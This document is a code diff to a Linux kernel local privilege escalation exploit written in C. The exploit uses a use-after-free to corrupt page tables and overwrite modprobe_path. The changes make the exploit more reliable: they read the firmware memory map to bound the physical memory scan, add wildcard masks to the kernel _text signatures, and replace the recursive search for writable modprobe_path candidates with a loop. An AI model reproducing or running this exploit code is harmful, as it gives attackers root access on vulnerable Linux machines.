@@ -26,9 +26,9 @@
 #include <stdlib.h>
 #include <assert.h>
 #include <sched.h>
+#include <errno.h>
 #include <sys/user.h>
 #include <sys/mman.h>
-#include <sys/sysinfo.h>
 #include <sys/socket.h>
 #include <sys/wait.h>
 #include <linux/if_alg.h>
@@ -139,6 +139,105 @@ int act(int act_fd, int code, int n, char *args)
  *  - perform uaf write using the dangling reference to the vulnerable object
  *  - change modprobe_path using the overwritten page table
  */
+
+/*
+ * This function returns the maximum RAM physical address on a x86_64 system
+ * or 0 in case of a failure.
+ * The address is extracted from the memory map provided by the firmware.
+ * The address is inclusive (see Documentation/ABI/testing/sysfs-firmware-memmap for more info).
+ * This function assumes that a single read() from sysfs gives full data, otherwise it fails.
+ */
+unsigned long get_max_ram_phys_addr(void)
+{
+	int i = 0;
+	unsigned long max_addr = 0;
+
+	for (i = 0;; i++) {
+		int ret = 0;
+		char path[64] = { 0 }; /* string with enough space for storing
+					  /sys/firmware/memmap/%d/type or
+					  /sys/firmware/memmap/%d/end */
+		int fd = -1;
+		ssize_t bytes = 0;
+		char system_ram_type[] = "System RAM\n";
+		char buf[32] = { 0 }; /* string with enough space for storing
+					 system_ram_type or end address */
+		unsigned long addr = 0;
+		char newline = 0;
+
+		ret = snprintf(path, sizeof(path), "/sys/firmware/memmap/%d/type", i);
+		if (ret < 0 || (size_t)ret >= sizeof(path)) {
+			printf("[-] failed to generate the memmap type path\n");
+			return 0;
+		}
+
+		fd = open(path, O_RDONLY);
+		if (fd < 0) {
+			if (errno != ENOENT) {
+				perror("[-] open memmap type failed");
+				return 0;
+			}
+			break; /* we have handled all firmware memmap entries */
+		}
+
+		bytes = read(fd, buf, sizeof(buf) - 1);
+		close(fd);
+		if (bytes <= 0) {
+			printf("[-] failed to read memmap type\n");
+			return 0;
+		}
+
+		if (buf[bytes - 1] != '\n') {
+			printf("[-] failed to read a full line from the memmap type\n");
+			return 0;
+		}
+
+		buf[bytes] = 0; /* since read() didn't return a null-terminated string */
+
+		/* Compare with system_ram_type including null byte */
+		if (strncmp(buf, system_ram_type, sizeof(system_ram_type)) != 0)
+			continue;
+
+		ret = snprintf(path, sizeof(path), "/sys/firmware/memmap/%d/end", i);
+		if (ret < 0 || (size_t)ret >= sizeof(path)) {
+			printf("[-] failed to generate the memmap end path\n");
+			return 0;
+		}
+
+		fd = open(path, O_RDONLY);
+		if (fd < 0) {
+			perror("[-] open memmap end failed");
+			return 0;
+		}
+
+		bytes = read(fd, buf, sizeof(buf) - 1);
+		close(fd);
+		if (bytes <= 0) {
+			printf("[-] failed to read memmap end address\n");
+			return 0;
+		}
+
+		buf[bytes] = 0; /* since read() didn't return a null-terminated string */
+
+		if (sscanf(buf, "%lx%c", &addr, &newline) != 2) {
+			printf("[-] invalid memmap end address\n");
+			return 0;
+		}
+
+		if (newline != '\n') {
+			printf("[-] failed to read a full line from the memmap end\n");
+			return 0;
+		}
+
+		if (addr > max_addr)
+			max_addr = addr;
+	}
+
+	if (max_addr == 0)
+		printf("[-] failed to read memmap RAM entries\n");
+
+	return max_addr;
+}
 
 /* clang-format off */
 #define PTE_INDEX_TO_VIRT(i) ((unsigned long)i << 12)
@@ -325,19 +424,35 @@ int get_modprobe_path(char *buf, size_t buf_size)
 	return EXIT_SUCCESS;
 }
 
+/* clang-format off */
 /*
- * The first 16 bytes of kernel _text. Collected on:
+ * The first 16 bytes of kernel _text. Must be collected on a live boot via gdb, tested on:
  *  1. Dozens of v6.x.x defconfig kernels,
  *  2. Ubuntu 6.12.28, 6.10.11, 6.6.89,
  *  3. Debian 6.12.25, 6.11.6, 6.1.10.
  */
-/* clang-format off */
 #define KERNEL_TEXT_PATTERNS                                                  \
 	{ "\x49\x89\xf7\x48\x8d\x25\x4e\x3f\xa0\x01\xb9\x01\x01\x00\xc0\x48", \
 	  "\x49\x89\xf7\x48\x8d\x25\x4e\x3f\xa0\x01\x48\x8d\x3d\xef\xff\xff", \
 	  "\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90", \
 	  "\xfc\x0f\x01\x15\xa0\xdc\x77\x03\xb8\x10\x00\x00\x00\x8e\xd8\x8e", \
 	  "\x48\x8d\x25\x51\x3f\xa0\x01\x48\x8d\x3d\xf2\xff\xff\xff\xb9\x01" }
+
+/*
+ * Some instructions contain a 4-byte displacement:
+ *
+ *   48 8d 25 XX XX XX XX - lea rsp, [rip + disp32]
+ *   48 8d 3d XX XX XX XX - lea rdi, [rip + disp32]
+ *   0f 01 15 XX XX XX XX - lgdt [rip + disp32]
+ *
+ * Those bytes may vary between kernel builds and even boots.
+ */
+#define KERNEL_TEXT_MASKS        \
+	{ "xxxxxx????xxxxxx",    \
+	  "xxxxxx????xxx???",    \
+	  "xxxxxxxxxxxxxxxx",    \
+	  "xxxx????xxxxxxxx",    \
+	  "xxx????xxx????xx" }
 /* clang-format on */
 
 #define KERNEL_TEXT_PATTERN_LEN 16
@@ -345,6 +460,7 @@ int get_modprobe_path(char *buf, size_t buf_size)
 int is_kernel_text(void *addr)
 {
 	char *patterns[] = KERNEL_TEXT_PATTERNS;
+	char *masks[] = KERNEL_TEXT_MASKS;
 	size_t n = sizeof(patterns) / sizeof(char *);
 	size_t i = 0;
 	size_t j = 0;
@@ -352,6 +468,8 @@ int is_kernel_text(void *addr)
 
 	for (i = 0; i < n; i++) {
 		for (j = 0; j < KERNEL_TEXT_PATTERN_LEN; j++) {
+			if (masks[i][j] == '?')
+				continue;
 			if (bytes[j] != patterns[i][j])
 				break;
 		}
@@ -379,7 +497,7 @@ void *memmem_modprobe_path_bruteforce(void *memory, size_t memory_size)
 	 * We search for kernel _text first.
 	 * It is always aligned by CONFIG_PHYSICAL_ALIGN.
 	 */
-	printf("[!] searching kernel _text in %p-%p\n", start, end);
+	printf("[!] searching kernel _text and modprobe_path in %p-%p\n", start, end);
 	while (offset < memory_size) {
 		if (is_kernel_text(start + offset)) {
 			kernel_text = start + offset;
@@ -388,7 +506,7 @@ void *memmem_modprobe_path_bruteforce(void *memory, size_t memory_size)
 		offset += CONFIG_PHYSICAL_ALIGN;
 	}
 	if (kernel_text == NULL) {
-		printf("[!] kernel _text is not found in this memory region\n");
+		printf("[-] kernel _text is not found in this memory region\n");
 		return NULL;
 	}
 	printf("[+] kernel _text is found at %p, now search modprobe_path\n", kernel_text);
@@ -405,33 +523,40 @@ void *memmem_modprobe_path_bruteforce(void *memory, size_t memory_size)
 	}
 
 	modprobe_path_len = strlen(modprobe_path);
-	modprobe_path_uaddr =
-		memmem(kernel_text, end - kernel_text, modprobe_path, modprobe_path_len);
-	if (modprobe_path_uaddr == NULL) {
-		printf("[!] modprobe_path is not found in this memory region\n");
-		return NULL;
+
+	start = kernel_text;
+	while (start < end) {
+		modprobe_path_uaddr = memmem(start, end - start, modprobe_path, modprobe_path_len);
+		if (modprobe_path_uaddr == NULL) {
+			printf("[-] modprobe_path is not found in this memory region\n");
+			return NULL;
+		}
+		printf("[+] found modprobe_path candidate at %p\n", modprobe_path_uaddr);
+
+		/* Test overwriting modprobe_path */
+		modprobe_path_uaddr[0] = 'x';
+		ret = get_modprobe_path(modprobe_path, sizeof(modprobe_path));
+		/* Return the initial value back for now */
+		modprobe_path_uaddr[0] = '/';
+		if (ret == EXIT_FAILURE)
+			return NULL;
+
+		if (modprobe_path[0] == 'x') {
+			printf("[+] testing modprobe_path overwriting succeeded\n");
+			return modprobe_path_uaddr;
+		}
+
+		printf("[!] modprobe_path overwriting failed, try the next candidate\n");
+		/*
+		 * We should search till the end of this GiB, since KERNEL_IMAGE_SIZE
+		 * is 1 GiB (if KASLR is enabled). See arch/x86/include/asm/page_64_types.h
+		 * in the kernel source code for more information.
+		 */
+		start = modprobe_path_uaddr + 1;
 	}
-	printf("[+] found modprobe_path candidate at %p\n", modprobe_path_uaddr);
 
-	/* Test overwriting modprobe_path */
-	modprobe_path_uaddr[0] = 'x';
-
-	ret = get_modprobe_path(modprobe_path, sizeof(modprobe_path));
-	if (ret == EXIT_FAILURE)
-		return NULL;
-
-	/* Return the initial value back for now */
-	modprobe_path_uaddr[0] = '/';
-
-	if (modprobe_path[0] != 'x') {
-		printf("[!] modprobe_path overwriting failed, start a new search\n");
-		/* Recursion */
-		return memmem_modprobe_path_bruteforce(modprobe_path_uaddr,
-						       end - modprobe_path_uaddr);
-	}
-
-	printf("[+] testing modprobe_path overwriting succeeded\n");
-	return modprobe_path_uaddr;
+	printf("[-] modprobe_path is not found in this memory region\n");
+	return NULL;
 }
 
 /* Fileless approach */
@@ -520,18 +645,15 @@ int main(void)
 	long reserved_from_n = 0;
 	long uaf_n = 0;
 	unsigned long phys_addr = 0;
-	struct sysinfo info = { 0 };
-	int huge_pages_n = 0;
+	unsigned long max_ram_phys_addr = 0;
 
 	printf("begin as: uid=%d, euid=%d\n", getuid(), geteuid());
 
-	if (sysinfo(&info) != 0) {
-		perror("[!] sysinfo");
+	max_ram_phys_addr = get_max_ram_phys_addr();
+	if (!max_ram_phys_addr)
 		goto end;
-	}
 
-	huge_pages_n = (info.totalram * info.mem_unit / 1024 / 1024 + 1023) / 1024;
-	printf("[!] physical memory can be addressed by %d GiB huge pages\n", huge_pages_n);
+	printf("[!] maximum RAM physical address: 0x%lx\n", max_ram_phys_addr);
 
 	ret = prepare_page_tables();
 	if (ret == EXIT_FAILURE)
@@ -684,7 +806,7 @@ int main(void)
 			continue;
 
 		printf("[+] corrupted PUD entry is detected, now search modprobe_path\n");
-		for (j = 0; j < huge_pages_n; j++) {
+		for (j = 0; j < max_ram_phys_addr / PUD_SIZE + 1; j++) {
 			/* Initially, PUD entry points to the first GiB of physical memory */
 			if (j != 0) {
 				/* Let's try the next GiB of physical memory */
